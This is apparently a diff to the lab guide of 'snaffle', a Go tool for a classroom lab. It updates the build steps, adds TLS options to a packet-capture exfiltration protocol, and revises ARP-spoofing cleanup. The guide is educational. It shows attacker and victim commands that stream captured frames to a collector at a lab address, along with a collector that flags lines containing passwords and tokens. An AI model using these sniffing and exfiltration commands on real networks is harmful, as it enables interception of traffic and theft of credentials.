@@ -49,12 +49,14 @@ There is no persistence, privilege escalation, stealth, antivirus evasion, or au
 
 ```text
 snaffle/
-├── main.go                  # sniff, collect, arp, and ifaces commands
+├── cmd/
+│   ├── snaffle/main.go      # sniff, collect, arp, and ifaces commands
+│   ├── crackxor/main.go     # Offline decryption practice CLI
+│   └── selftest/main.go     # Collector protocol self-test
+├── internal/                # Capture, protocol, inspection, collector, and helpers
+├── docs/                    # Architecture, protocol, testing, and limitations
 ├── go.mod                   # Go module and dependency versions
 ├── go.sum                   # Dependency checksums
-├── tools/
-│   ├── crackxor/main.go     # Offline decryption practice
-│   └── selftest/main.go     # Collector protocol self-test
 ├── README.md
 └── LAB_GUIDE.md             # This guide
 ```
@@ -93,9 +95,9 @@ Clone and build:
 git clone https://github.com/AnouarMohamed/snaffle.git
 cd snaffle
 go mod download
-go build -o snaffle .
-go build -o crackxor ./tools/crackxor
-go build -o selftest ./tools/selftest
+go build -o snaffle ./cmd/snaffle
+go build -o crackxor ./cmd/crackxor
+go build -o selftest ./cmd/selftest
 ```
 
 The build produces three files in the current directory:
@@ -512,7 +514,7 @@ tshark -r "$PCAP" \
 
 On the attacker:
 
-1. Press **Ctrl-C** in the ARP terminal and wait for `restored, bye`.
+1. Press **Ctrl-C** in the ARP terminal and wait for the restoration-attempt message. Verify both hosts' neighbor tables afterward; transmitted restoration replies are not independent verification.
 2. Restore the previous forwarding value:
 
    ```bash
@@ -546,72 +548,48 @@ ping -c 2 192.168.56.20
 
 ## 8. Understand the capture and exfiltration protocol
 
-`sniff` and `collect` use a small custom TCP protocol.
-
-The first message is a JSON hello:
-
-```json
-{"host":"victim","iface":"enp0s8","linktype":1}
-```
-
-It tells the collector the source hostname, capture interface, and pcap link type. The collector needs the link type to decode and write frames correctly.
-
-Every captured frame then has a JSON metadata header:
-
-```json
-{"ts":1760000000000000000,"olen":342}
-```
-
-- `ts`: capture timestamp in Unix nanoseconds.
-- `olen`: original frame length on the wire.
-
-Each message has this binary layout:
+`sniff` and `collect` use version 1 of a length-prefixed protocol. Every message has this binary layout:
 
 ```text
 Offset  Size  Meaning
 0       4     Big-endian total message length, including these 6 framing bytes
 4       2     Big-endian JSON header length
-6       N     JSON hello or packet metadata
-6+N     ...   Raw captured frame bytes; empty for the hello
+6       N     Strictly validated JSON message header
+6+N     ...   Raw captured frame bytes for FRAME; empty for control messages
 ```
 
-The collector writes received frame bytes into a standard pcap. It does not convert them into a text log, so Wireshark, `tshark`, and `tcpdump` can analyze them normally.
+The first message is `HELLO`, followed by sequence-numbered `FRAME` and `HEARTBEAT` messages. `ERROR` reports protocol failures and `CLOSE` ends a session. The JSON includes capture interface and link type in the hello, and Unix-nanosecond timestamps plus original wire lengths in frames.
 
-### Plaintext and `-k` mode
+The collector writes received frame bytes into a standard PCAP with nanosecond timestamps. It does not convert frames into a text log, so Wireshark, `tshark`, and `tcpdump` can analyze them normally. See [docs/protocol.md](docs/protocol.md) for exact fields, limits, sequencing, and error behavior.
 
-Without `-k`, frame payloads cross the exfiltration connection unchanged.
+### Plaintext, TLS, and `-k` mode
 
-With matching keys on both sides:
+Without TLS or `-k`, frame payloads cross the connection unchanged. For authenticated transport, configure the collector with a certificate and the sniffer with its trusted CA:
 
 ```bash
 # Attacker
-./snaffle collect -l 192.168.56.10:4444 -o loot/xor -k labkey
+./snaffle collect -l 192.168.56.10:4444 -o loot/tls \
+  -tls-cert server-cert.pem -tls-key server-key.pem
 
 # Victim
-sudo ./snaffle sniff -i "$IFACE" -a 192.168.56.10:4444 -k labkey
+sudo ./snaffle sniff -i "$IFACE" -a 192.168.56.10:4444 \
+  -tls-ca lab-ca.pem -tls-server-name collector.lab
 ```
 
-only the raw frame payload is XOR-obfuscated. The collector reverses it before writing the pcap.
+Add `-tls-client-ca lab-ca.pem` on the collector and `-tls-cert`/`-tls-key` on the sniffer for mutual TLS. `-tls-insecure` disables server verification and is only for disposable lab certificates.
 
-This is **not secure encryption**:
-
-- The JSON headers remain plaintext.
-- Repeating XOR is weak and easy to analyze.
-- There is no authentication, integrity protection, or forward secrecy.
-- A wrong collector key produces a corrupted pcap.
-
-Use plaintext mode for the normal lab. The `-k` option exists to study encoding and detection, not to hide real activity.
+With matching `-k` keys and no TLS, only the raw frame payload is XOR-obfuscated. Repeating XOR has no authentication or meaningful confidentiality, headers remain plaintext, and a wrong key corrupts the PCAP. It exists for encoding exercises, not secure transport. Do not treat it as a substitute for TLS.
 
 ### What the quick-hit output does and does not do
 
-The collector decodes individual packets and prints:
+The collector performs bounded TCP sequence-aware reassembly and prints:
 
-- HTTP request lines for common methods.
-- DNS query names.
-- TLS ClientHello SNI when it begins in that packet.
-- Lines containing strings such as `password`, `login`, `token`, or `flag{`.
+- HTTP request lines, including requests split across ordinary TCP segments.
+- DNS names over UDP and reassembled TCP DNS.
+- TLS ClientHello SNI from a reassembled unencrypted handshake.
+- Heuristic lines containing strings such as `password`, `login`, `token`, or `flag{`.
 
-It is not a full TCP stream reassembler. A request split across unusual segment boundaries may not produce a quick hit even though its packets are still present in the pcap.
+It is not a full endpoint TCP-stack emulator and does not decrypt application protocols. Flow count, memory, buffering, and expiration are bounded. See [docs/limitations.md](docs/limitations.md) before interpreting missing or heuristic results.
 
 ---
 
